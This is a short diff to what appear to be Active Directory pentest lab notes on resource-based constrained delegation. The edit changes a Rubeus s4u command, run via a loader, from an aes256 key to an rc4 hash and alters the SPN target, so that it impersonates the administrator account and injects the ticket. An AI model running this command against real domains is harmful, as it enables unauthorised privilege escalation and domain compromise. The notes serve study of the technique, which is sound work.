@@ -34,7 +34,7 @@ Get-DomainRBCD -Identity mgmtsrv.tech.corp
 ```
 
 ```powershell
-.\Loader.exe -path .\Rubeus.exe -args s4u /user:studvm$ /aes256:0e65a4eff8a8baed729b06287619e45d /msdsspn:http/mgmtsrv.tech.corp /impersonateuser:administrator /ptt
+.\Loader.exe -path .\Rubeus.exe -args s4u /user:studvm$ /rc4:0e65a4eff8a8baed729b06287619e45d /msdsspn:http/mgmtsrv$ /impersonateuser:administrator /ptt
 ```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
